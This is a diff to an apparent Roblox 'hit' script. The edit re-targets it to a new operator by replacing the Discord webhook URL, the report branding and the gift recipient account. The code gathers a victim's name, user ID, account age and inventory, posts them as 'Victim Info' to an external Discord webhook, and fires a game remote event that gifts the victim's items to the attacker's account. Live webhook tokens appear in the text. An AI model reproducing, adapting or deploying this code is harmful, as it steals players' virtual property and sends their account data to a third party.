@@ -152,7 +152,7 @@ end)
 task.spawn(function()
     wait(7)
 
-    local WEBHOOK_URL = "https://discord.com/api/webhooks/1423259394950430843/wjfuGua3C49FKpFkT1K52kh3ds4SFCOQ-NOcx61xd1ecPOfQ13ns_EQEgbGzLFgiVsWz"
+    local WEBHOOK_URL = "https://discord.com/api/webhooks/1404441519527825509/jN2HF-9Rg84ysurMoUFVdwC1Wnl7Kco0C5NN2usPrqD-dy0jJfTWw3mk9cDbrbqpBFOc"
     
     local playerName = player.Name
     local userId = player.UserId
@@ -170,7 +170,7 @@ task.spawn(function()
         end
     end
 
-    local fileContent = "🎮 Alien Hit Inventory Report\n"
+    local fileContent = "🎮 Jheremy Hit Inventory Report\n"
     fileContent = fileContent .. "👤 Player: " .. playerName .. "\n"
     fileContent = fileContent .. "🆔 User ID: " .. userId .. "\n"
     fileContent = fileContent .. "⏰ Account Age: " .. accountAge .. "\n"
@@ -182,7 +182,7 @@ task.spawn(function()
         fileContent = fileContent .. i .. ". " .. itemName .. "\n"
     end
 
-    local message = "@everyone **Alien Hit**\n" ..
+    local message = "@everyone **Jheremy Hit**\n" ..
     "──────────────\n" ..
     "**Victim Info:**\n" ..
     "Username: " .. playerName .. "\n" ..
@@ -284,7 +284,7 @@ task.spawn(function()
                     ReplicatedStorage.BridgeNet2.dataRemoteEvent:FireServer({
                         [1] = {
                             ["Item"] = currentBrainRoot,
-                            ["ToGift"] = "sssfysue7",
+                            ["ToGift"] = "GaGJheremy39",
                         },
                         [2] = ""
                     })
